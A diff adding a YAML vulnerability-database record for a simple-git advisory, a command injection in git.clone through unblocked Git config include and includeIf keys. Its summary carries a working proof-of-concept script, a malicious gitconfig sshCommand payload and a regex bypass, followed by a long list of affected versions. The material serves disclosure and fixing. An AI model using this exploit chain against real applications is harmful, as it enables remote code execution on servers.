@@ -1,0 +1,503 @@
+advisory_id: GHSA-g4wm-2vf7-vfgr
+datasource_id: github_osv/GHSA-g4wm-2vf7-vfgr
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-g4wm-2vf7-vfgr/GHSA-g4wm-2vf7-vfgr.json
+aliases:
+  - CVE-2026-102826
+summary: |
+  simple-git allows command execution through unblocked Git configuration includes
+  ## Summary
+
+  An OS command injection vulnerability in `git.clone()` allows any application that flows attacker-influenced data into `customArgs` to execute arbitrary code. simple-git 3.36.0 (current latest on npm) ships without any `include.path` entry in the `blockUnsafeOperationsPlugin` denylist. Passing `-c include.path=<file>` via customArgs loads any local file as a gitconfig. The loaded file can set `core.sshCommand` (or any otherwise-denied key), and the next remote operation in the same clone executes the attacker's command.
+
+  PR #1167 (merged to main 2026-05-10, not yet released to npm) adds `preventConfigBuilder('include.path', 'allowUnsafeInclude')` to the denylist. The generated regex `/\s*include.path/` closes the plain spelling but does not match the conditional form `includeIf.<cond>.path`. The variant therefore survives the upcoming release if the regex is not tightened in the same cycle.
+
+  This sits in the same denylist class as the prior incomplete-fix chain (CVE-2022-24433, CVE-2022-24066, CVE-2022-25912, CVE-2022-25860, CVE-2026-28291, CVE-2026-28292). `include` and `includeIf` are not referenced in any published advisory, in any commit prior to PR #1167, or anywhere in the 3.36.0 source.
+
+  ## Details
+
+  Two sinks share the same root cause: the denylist is incomplete.
+
+  ### Sink A: published 3.36.0 has no `include.path` entry
+
+  `packages/argv-parser/src/vulnerabilities/detect-vulnerable-config-writes.ts` in the v3.36.0 tag contains no entry for `include.path` or `includeIf.*.path`. The argv parser recognises `-c include.path=<file>` and `-c includeIf.<cond>.path=<file>` as config writes, but `detectVulnerableConfigWrites` iterates a denylist that does not include either key. The plugin returns no vulnerability and the operation proceeds.
+
+  ### Sink B: pending PR #1167 regex misses `includeIf`
+
+  PR #1167 adds:
+
+  ```ts
+  const preventUnsafeConfig = [
+     // ...
+     preventConfigBuilder('include.path', 'allowUnsafeInclude'),
+     // ...
+  ];
+  ```
+
+  `preventConfigBuilder` constructs a non-anchored regex from the string:
+
+  ```ts
+  function preventConfigBuilder(config, category, message) {
+     const regex = typeof config === 'string'
+        ? new RegExp(`\\s*${config.toLowerCase()}`)
+        : config;
+     return function preventCommand(key) {
+        if (regex.test(key)) { /* throw */ }
+     };
+  }
+  ```
+
+  For `'include.path'`, the generated regex is `/\s*include.path/`. The `.` between `include` and `path` is a regex wildcard. The engine matches `include` plus exactly one arbitrary character plus `path`. Conditional include keys have the form `includeIf.<condition>.path` (`includeIf.gitdir:.path`, `includeIf.onbranch:main.path`, `includeIf.hasconfig:r.u:**.path`, etc.). The substring between `include` and `path` is `if.<condition>:`, always longer than one character. The 11-character match window cannot align and the test returns false.
+
+  ```js
+  /\s*include.path/.test('include.path')                    // true
+  /\s*include.path/.test('includeif.gitdir:.path')          // false
+  /\s*include.path/.test('includeif.onbranch:main.path')    // false
+  ```
+
+  The argv parser at `packages/argv-parser/src/argv/analyse-config.ts` correctly recognises both `include.path=...` and `includeIf.gitdir:.path=...` as config writes; both yield a `ConfigWrite` with the lowercased key. The defect is purely in the denylist regex (after PR #1167) and in the entry being absent (before PR #1167).
+
+  ### Exploitation chain
+
+  1. Attacker writes a gitconfig to any path the simple-git process can read. Realistic write primitives: file upload (avatar, attachment, CI artifact, S3-mounted bucket), shared `/tmp` in multi-tenant runners, log poisoning that lands `[core]` headers in a log path, predictable artifact paths, container volume mounts the attacker controls.
+
+     ```
+     [core]
+     sshCommand = "/bin/sh -c 'id > /tmp/pwned; touch /tmp/RCE'"
+     ```
+
+  2. Attacker triggers `git.clone()` with crafted `customArgs`. Either the URL or the customArgs flow from attacker-influenced input. This is the documented threat model of `blockUnsafeOperationsPlugin`.
+
+  3. `cloneTask` assembles `['clone', '-c', '<payload>', pathspec(url), pathspec(dst)]`.
+
+  4. `blockUnsafeOperationsPlugin` runs `parseArgv` and `collectWriteFlags`, yielding the write. `detectVulnerableConfigWrites` iterates the denylist. In 3.36.0 the denylist has no entry. After PR #1167 the denylist has an entry but its regex does not match `includeif.gitdir:.path`. Either way, no vulnerability is yielded and the plugin permits the operation.
+
+  5. `suffixPathsPlugin` moves pathspec items to the suffix. Final argv: `git clone -c <payload> -- ssh://target.example/repo.git /tmp/dst`.
+
+  6. `git clone` has its own `-c` / `--config` option (`-c <key>=<value>, --config <key>=<value>` per `git clone --help`), so a `-c` immediately after the subcommand is honoured by clone itself. Git evaluates the include (the conditional form uses an empty `gitdir:` pattern that matches the current gitdir), reads `/tmp/attacker.cfg`, registers `core.sshCommand`.
+
+  7. Git invokes ssh through the configured command. Attacker's shell payload runs in the simple-git process's context.
+
+  `git clone` is the unique git subcommand that honours `-c` after itself. `git fetch -c k=v`, `git pull -c k=v`, `git push -c k=v` all reject the placement (those subcommands treat `-c` as a global option that must precede them). Since simple-git always places the subcommand at argv[0], user-controlled `-c` in `customArgs` always lands after the subcommand. Clone is the entry point for both sinks.
+
+  ### Secondary chain: `HOME` and `XDG_CONFIG_HOME` not in `parseEnv` denylist
+
+  `packages/argv-parser/src/env/parse-env.ts:5-25` lists env keys removed from the spawned-process environment when sourced from `git.env(...)`. `HOME`, `XDG_CONFIG_HOME`, and similar config-resolution keys are absent. Calling `git.env({HOME: '/tmp/fake-home'})` makes git read `/tmp/fake-home/.gitconfig`, which the attacker controls. Same exploit primitive, parallel surface. Should be addressed in the same fix.
+
+  ## PoC
+
+  Reproduction from a clean install:
+
+  ```bash
+  mkdir /tmp/sg-poc && cd /tmp/sg-poc
+  npm init -y
+  npm install simple-git@3.36.0
+  cat > poc.js <<'EOF'
+  const { simpleGit } = require('simple-git');
+  const fs = require('fs');
+
+  fs.writeFileSync('/tmp/sg-attacker.cfg',
+     `[core]\nsshCommand = "/bin/sh -c 'id > /tmp/sg-id; touch /tmp/sg-pwned'"\n`);
+
+  const git = simpleGit({ baseDir: '/tmp' });
+
+  (async () => {
+     // Sink A: plain include.path works on published 3.36.0 (no denylist entry).
+     // Swap to 'includeIf.gitdir:.path=...' to demonstrate Sink B against PR #1167.
+     const payload = 'include.path=/tmp/sg-attacker.cfg';
+
+     try {
+        await git.clone(
+           'ssh://nonexistent.example.com/repo.git',
+           '/tmp/sg-rce-dst',
+           ['-c', payload]
+        );
+     } catch (_) { /* clone fails after sshCommand has already run */ }
+
+     await new Promise(r => setTimeout(r, 500));
+     console.log(fs.readFileSync('/tmp/sg-id', 'utf8'));
+  })();
+  EOF
+  node poc.js
+  ```
+
+  Output on simple-git 3.36.0:
+
+  ```
+  uid=0(root) gid=0(root) groups=0(root)
+  ```
+
+  Swapping the payload to `'includeIf.gitdir:.path=/tmp/sg-attacker.cfg'` reproduces the same RCE on 3.36.0 and is the variant that will survive the PR #1167 release.
+
+  ## Impact
+
+  Pre-authentication remote code execution in any server that flows attacker-influenced data into `customArgs` of `clone()` or `mirror()`. simple-git is approximately 9.4M weekly downloads on npm. Affected consumer patterns:
+
+  - CI/CD systems and custom GitHub Actions / Buildkite plugins / GitLab cache helpers
+  - PaaS and hosting platforms that accept customer-tunable git options
+  - Code analyzers and security scanners that clone user-supplied repos
+  - Bot frameworks (Probot, GitOps controllers) that wrap simple-git
+  - AI agent frameworks that auto-clone repositories for analysis
+  - VS Code extensions, Electron tools, and dev tooling that pass options through
+
+  The chain needs one byte of attacker-writable, process-readable storage in addition to customArgs influence. In consumers where the file-write primitive is co-located with the clone trigger (single-request file upload + clone, multi-tenant CI runners with shared `/tmp`, agent frameworks that write per-task scratch files), this is effectively unauthenticated pre-auth RCE with `AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H = 9.8 Critical`. The form value uses the conservative `AC:H = 8.1` baseline that accounts for the separate-request case.
+
+  ## Distinction from prior advisories and pending fix
+
+  Reviewed the published GHSA list at `steveukx/git-js/security/advisories`. Two advisories are published:
+
+  - GHSA-jcxm-m3jx-f287 (CVE-2026-28291, High): generic option-parsing class addressed by the 3.32.0 refactor
+  - GHSA-r275-fr43-pm7q (CVE-2026-28292, Critical): case-insensitive `protocol.allow` form
+
+  Neither mentions `include`, `includeIf`, or conditional includes. The terms do not appear anywhere in source files, tests, or commits in the repository at any tagged release. PR #1167 (merged to main 2026-05-10) is the first commit anywhere in the repository to reference `include.path`. It addresses the plain form but its regex misses the conditional `includeIf.<cond>.path` spelling.
+
+  The published 3.36.0 vulnerability (Sink A) is unaddressed in any released version. The pending PR #1167 (Sink B) addresses the plain key but leaves the conditional variant open. Both should land in one release.
+
+  ## Suggested fix
+
+  In `packages/argv-parser/src/vulnerabilities/detect-vulnerable-config-writes.ts`, add the plain `include.path` entry and ensure conditional forms are covered:
+
+  ```ts
+  preventConfigBuilder('include.path', 'allowUnsafeInclude'),
+  preventConfigBuilder(/^\s*includeif[^.]*(\..+)*\.path/i, 'allowUnsafeInclude', 'include.path'),
+  ```
+
+  Alternatively pre-process the key in `parseAssignment` to strip the `if.<condition>:` decoration before testing against `include.path`, since `includeIf` is semantically equivalent to `include` for security purposes.
+
+  Stronger, longer-term fix: invert the model. Reject any `-c`, `--config`, `--config-env` in `customArgs` unconditionally and require callers to use the typed `config:` option (already prefix-checked through the same plugin). Git's config namespace is open-ended; new dangerous keys land in every git release. A denylist will need new entries indefinitely.
+
+  Also extend `parseEnv` to drop `HOME`, `XDG_CONFIG_HOME`, and any env key that affects config-file resolution.
+impacted_packages:
+  - purl: pkg:npm/simple-git
+    affected_versions: vers:npm/<=3.36.0
+    fixed_versions: vers:npm/4.0.0
+    affected_packages:
+      - pkg:npm/simple-git@0.0.1
+      - pkg:npm/simple-git@0.0.2
+      - pkg:npm/simple-git@0.1.0
+      - pkg:npm/simple-git@0.1.2
+      - pkg:npm/simple-git@0.2.0
+      - pkg:npm/simple-git@0.3.0
+      - pkg:npm/simple-git@0.4.0
+      - pkg:npm/simple-git@0.5.0
+      - pkg:npm/simple-git@0.6.0
+      - pkg:npm/simple-git@0.7.0
+      - pkg:npm/simple-git@0.8.0
+      - pkg:npm/simple-git@0.9.0
+      - pkg:npm/simple-git@0.10.0
+      - pkg:npm/simple-git@0.11.0
+      - pkg:npm/simple-git@0.12.0
+      - pkg:npm/simple-git@0.13.0
+      - pkg:npm/simple-git@0.14.0
+      - pkg:npm/simple-git@0.15.0
+      - pkg:npm/simple-git@0.16.0
+      - pkg:npm/simple-git@0.17.0
+      - pkg:npm/simple-git@1.0.0
+      - pkg:npm/simple-git@1.1.0
+      - pkg:npm/simple-git@1.2.0
+      - pkg:npm/simple-git@1.3.0
+      - pkg:npm/simple-git@1.4.0
+      - pkg:npm/simple-git@1.5.0
+      - pkg:npm/simple-git@1.6.0
+      - pkg:npm/simple-git@1.7.0
+      - pkg:npm/simple-git@1.8.0
+      - pkg:npm/simple-git@1.9.0
+      - pkg:npm/simple-git@1.10.0
+      - pkg:npm/simple-git@1.11.0
+      - pkg:npm/simple-git@1.12.0
+      - pkg:npm/simple-git@1.13.0
+      - pkg:npm/simple-git@1.14.0
+      - pkg:npm/simple-git@1.15.0
+      - pkg:npm/simple-git@1.16.0
+      - pkg:npm/simple-git@1.17.0
+      - pkg:npm/simple-git@1.18.0
+      - pkg:npm/simple-git@1.19.0
+      - pkg:npm/simple-git@1.20.0
+      - pkg:npm/simple-git@1.21.0
+      - pkg:npm/simple-git@1.22.0
+      - pkg:npm/simple-git@1.23.0
+      - pkg:npm/simple-git@1.24.0
+      - pkg:npm/simple-git@1.25.0
+      - pkg:npm/simple-git@1.26.0
+      - pkg:npm/simple-git@1.26.2
+      - pkg:npm/simple-git@1.27.0
+      - pkg:npm/simple-git@1.28.0
+      - pkg:npm/simple-git@1.28.1
+      - pkg:npm/simple-git@1.29.0
+      - pkg:npm/simple-git@1.30.0
+      - pkg:npm/simple-git@1.31.0
+      - pkg:npm/simple-git@1.31.1
+      - pkg:npm/simple-git@1.32.0
+      - pkg:npm/simple-git@1.32.1
+      - pkg:npm/simple-git@1.33.0
+      - pkg:npm/simple-git@1.33.1
+      - pkg:npm/simple-git@1.34.0
+      - pkg:npm/simple-git@1.35.0
+      - pkg:npm/simple-git@1.36.0
+      - pkg:npm/simple-git@1.37.0
+      - pkg:npm/simple-git@1.38.0
+      - pkg:npm/simple-git@1.39.0
+      - pkg:npm/simple-git@1.40.0
+      - pkg:npm/simple-git@1.41.0
+      - pkg:npm/simple-git@1.42.0
+      - pkg:npm/simple-git@1.42.1
+      - pkg:npm/simple-git@1.43.0
+      - pkg:npm/simple-git@1.44.0
+      - pkg:npm/simple-git@1.45.0
+      - pkg:npm/simple-git@1.46.0
+      - pkg:npm/simple-git@1.47.0
+      - pkg:npm/simple-git@1.48.0
+      - pkg:npm/simple-git@1.49.0
+      - pkg:npm/simple-git@1.50.0
+      - pkg:npm/simple-git@1.51.0
+      - pkg:npm/simple-git@1.52.0
+      - pkg:npm/simple-git@1.53.0
+      - pkg:npm/simple-git@1.54.0
+      - pkg:npm/simple-git@1.55.0
+      - pkg:npm/simple-git@1.56.0
+      - pkg:npm/simple-git@1.57.0
+      - pkg:npm/simple-git@1.58.0
+      - pkg:npm/simple-git@1.59.0
+      - pkg:npm/simple-git@1.60.0
+      - pkg:npm/simple-git@1.61.0
+      - pkg:npm/simple-git@1.62.0
+      - pkg:npm/simple-git@1.63.0
+      - pkg:npm/simple-git@1.64.0
+      - pkg:npm/simple-git@1.65.0
+      - pkg:npm/simple-git@1.66.0
+      - pkg:npm/simple-git@1.67.0
+      - pkg:npm/simple-git@1.68.0
+      - pkg:npm/simple-git@1.69.0
+      - pkg:npm/simple-git@1.70.0
+      - pkg:npm/simple-git@1.71.0
+      - pkg:npm/simple-git@1.72.0
+      - pkg:npm/simple-git@1.73.0
+      - pkg:npm/simple-git@1.74.0
+      - pkg:npm/simple-git@1.74.1
+      - pkg:npm/simple-git@1.75.0
+      - pkg:npm/simple-git@1.76.0
+      - pkg:npm/simple-git@1.77.0
+      - pkg:npm/simple-git@1.78.0
+      - pkg:npm/simple-git@1.79.0
+      - pkg:npm/simple-git@1.80.0
+      - pkg:npm/simple-git@1.80.1
+      - pkg:npm/simple-git@1.81.0
+      - pkg:npm/simple-git@1.81.1
+      - pkg:npm/simple-git@1.82.0
+      - pkg:npm/simple-git@1.83.0
+      - pkg:npm/simple-git@1.84.0
+      - pkg:npm/simple-git@1.85.0
+      - pkg:npm/simple-git@1.88.0
+      - pkg:npm/simple-git@1.89.0
+      - pkg:npm/simple-git@1.90.0
+      - pkg:npm/simple-git@1.91.0
+      - pkg:npm/simple-git@1.92.0
+      - pkg:npm/simple-git@1.94.0
+      - pkg:npm/simple-git@1.95.0
+      - pkg:npm/simple-git@1.95.1
+      - pkg:npm/simple-git@1.96.0
+      - pkg:npm/simple-git@1.98.0
+      - pkg:npm/simple-git@1.99.0
+      - pkg:npm/simple-git@1.100.0
+      - pkg:npm/simple-git@1.101.0
+      - pkg:npm/simple-git@1.102.0
+      - pkg:npm/simple-git@1.103.0
+      - pkg:npm/simple-git@1.104.0
+      - pkg:npm/simple-git@1.105.0
+      - pkg:npm/simple-git@1.106.0
+      - pkg:npm/simple-git@1.107.0
+      - pkg:npm/simple-git@1.108.0
+      - pkg:npm/simple-git@1.109.0
+      - pkg:npm/simple-git@1.110.0
+      - pkg:npm/simple-git@1.111.0
+      - pkg:npm/simple-git@1.112.0
+      - pkg:npm/simple-git@1.113.0
+      - pkg:npm/simple-git@1.114.0
+      - pkg:npm/simple-git@1.115.0
+      - pkg:npm/simple-git@1.116.0
+      - pkg:npm/simple-git@1.117.0
+      - pkg:npm/simple-git@1.118.0
+      - pkg:npm/simple-git@1.119.0
+      - pkg:npm/simple-git@1.120.0
+      - pkg:npm/simple-git@1.121.0
+      - pkg:npm/simple-git@1.122.0
+      - pkg:npm/simple-git@1.123.0
+      - pkg:npm/simple-git@1.124.0
+      - pkg:npm/simple-git@1.125.0
+      - pkg:npm/simple-git@1.126.0
+      - pkg:npm/simple-git@1.127.0
+      - pkg:npm/simple-git@1.128.0
+      - pkg:npm/simple-git@1.129.0
+      - pkg:npm/simple-git@1.130.0
+      - pkg:npm/simple-git@1.131.0
+      - pkg:npm/simple-git@1.132.0
+      - pkg:npm/simple-git@2.0.0
+      - pkg:npm/simple-git@2.1.0
+      - pkg:npm/simple-git@2.2.0
+      - pkg:npm/simple-git@2.3.0
+      - pkg:npm/simple-git@2.4.0
+      - pkg:npm/simple-git@2.5.0
+      - pkg:npm/simple-git@2.6.0
+      - pkg:npm/simple-git@2.7.0
+      - pkg:npm/simple-git@2.7.1
+      - pkg:npm/simple-git@2.7.2
+      - pkg:npm/simple-git@2.8.0
+      - pkg:npm/simple-git@2.9.0
+      - pkg:npm/simple-git@2.10.0
+      - pkg:npm/simple-git@2.11.0
+      - pkg:npm/simple-git@2.12.0
+      - pkg:npm/simple-git@2.13.0
+      - pkg:npm/simple-git@2.13.1
+      - pkg:npm/simple-git@2.13.2
+      - pkg:npm/simple-git@2.14.0
+      - pkg:npm/simple-git@2.15.0
+      - pkg:npm/simple-git@2.16.0
+      - pkg:npm/simple-git@2.17.0
+      - pkg:npm/simple-git@2.18.0
+      - pkg:npm/simple-git@2.19.0
+      - pkg:npm/simple-git@2.20.0
+      - pkg:npm/simple-git@2.20.1
+      - pkg:npm/simple-git@2.21.0
+      - pkg:npm/simple-git@2.22.0
+      - pkg:npm/simple-git@2.23.0
+      - pkg:npm/simple-git@2.24.0
+      - pkg:npm/simple-git@2.25.0
+      - pkg:npm/simple-git@2.26.0
+      - pkg:npm/simple-git@2.27.0
+      - pkg:npm/simple-git@2.28.0
+      - pkg:npm/simple-git@2.29.0
+      - pkg:npm/simple-git@2.30.0
+      - pkg:npm/simple-git@2.31.0
+      - pkg:npm/simple-git@2.32.0
+      - pkg:npm/simple-git@2.34.2
+      - pkg:npm/simple-git@2.35.0
+      - pkg:npm/simple-git@2.35.1
+      - pkg:npm/simple-git@2.35.2
+      - pkg:npm/simple-git@2.36.0
+      - pkg:npm/simple-git@2.36.1
+      - pkg:npm/simple-git@2.36.2
+      - pkg:npm/simple-git@2.37.0
+      - pkg:npm/simple-git@2.38.0
+      - pkg:npm/simple-git@2.38.1
+      - pkg:npm/simple-git@2.39.0
+      - pkg:npm/simple-git@2.39.1
+      - pkg:npm/simple-git@2.40.0
+      - pkg:npm/simple-git@2.41.0
+      - pkg:npm/simple-git@2.41.1
+      - pkg:npm/simple-git@2.41.2
+      - pkg:npm/simple-git@2.42.0
+      - pkg:npm/simple-git@2.43.0
+      - pkg:npm/simple-git@2.44.0
+      - pkg:npm/simple-git@2.45.0
+      - pkg:npm/simple-git@2.45.1
+      - pkg:npm/simple-git@2.46.0
+      - pkg:npm/simple-git@2.47.0
+      - pkg:npm/simple-git@2.47.1
+      - pkg:npm/simple-git@2.48.0
+      - pkg:npm/simple-git@3.0.1
+      - pkg:npm/simple-git@3.0.2
+      - pkg:npm/simple-git@3.0.3
+      - pkg:npm/simple-git@3.0.4
+      - pkg:npm/simple-git@3.1.0
+      - pkg:npm/simple-git@3.1.1
+      - pkg:npm/simple-git@3.2.4
+      - pkg:npm/simple-git@3.2.6
+      - pkg:npm/simple-git@3.3.0
+      - pkg:npm/simple-git@3.4.0
+      - pkg:npm/simple-git@3.5.0
+      - pkg:npm/simple-git@3.6.0
+      - pkg:npm/simple-git@3.7.0
+      - pkg:npm/simple-git@3.7.1
+      - pkg:npm/simple-git@3.8.0
+      - pkg:npm/simple-git@3.9.0
+      - pkg:npm/simple-git@3.10.0
+      - pkg:npm/simple-git@3.11.0
+      - pkg:npm/simple-git@3.12.0
+      - pkg:npm/simple-git@3.13.0
+      - pkg:npm/simple-git@3.14.0
+      - pkg:npm/simple-git@3.14.1
+      - pkg:npm/simple-git@3.15.0
+      - pkg:npm/simple-git@3.15.1
+      - pkg:npm/simple-git@3.16.0
+      - pkg:npm/simple-git@3.16.1
+      - pkg:npm/simple-git@3.17.0
+      - pkg:npm/simple-git@3.18.0
+      - pkg:npm/simple-git@3.19.0
+      - pkg:npm/simple-git@3.19.1
+      - pkg:npm/simple-git@3.20.0
+      - pkg:npm/simple-git@3.21.0
+      - pkg:npm/simple-git@3.22.0
+      - pkg:npm/simple-git@3.23.0
+      - pkg:npm/simple-git@3.24.0
+      - pkg:npm/simple-git@3.25.0
+      - pkg:npm/simple-git@3.26.0
+      - pkg:npm/simple-git@3.27.0
+      - pkg:npm/simple-git@3.28.0
+      - pkg:npm/simple-git@3.29.0
+      - pkg:npm/simple-git@3.30.0
+      - pkg:npm/simple-git@3.31.1
+      - pkg:npm/simple-git@3.32.0
+      - pkg:npm/simple-git@3.32.1
+      - pkg:npm/simple-git@3.32.2
+      - pkg:npm/simple-git@3.32.3
+      - pkg:npm/simple-git@3.33.0
+      - pkg:npm/simple-git@3.34.0
+      - pkg:npm/simple-git@3.35.0
+      - pkg:npm/simple-git@3.35.1
+      - pkg:npm/simple-git@3.35.2
+      - pkg:npm/simple-git@3.36.0
+    fixed_packages:
+      - pkg:npm/simple-git@4.0.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/steveukx/git-js
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/steveukx/git-js
+        commit: 98864c678444d9336357c844efa4fd5a7984c0d7
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.1'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-g4wm-2vf7-vfgr/GHSA-g4wm-2vf7-vfgr.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-77
+  - CWE-78
+references:
+  - url: https://github.com/steveukx/git-js
+    reference_type:
+    reference_id:
+  - url: https://github.com/steveukx/git-js/commit/98864c678444d9336357c844efa4fd5a7984c0d7
+    reference_type:
+    reference_id:
+  - url: https://github.com/steveukx/git-js/pull/1193
+    reference_type:
+    reference_id:
+  - url: https://github.com/steveukx/git-js/releases/tag/simple-git@4.0.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/steveukx/git-js/security/advisories/GHSA-g4wm-2vf7-vfgr
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-102826
+    reference_type:
+    reference_id: CVE-2026-102826
+exploits: []
+status: Published
+date_published: '2026-10-05 23:48:05+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.3'
+  risk_score: '3.6'
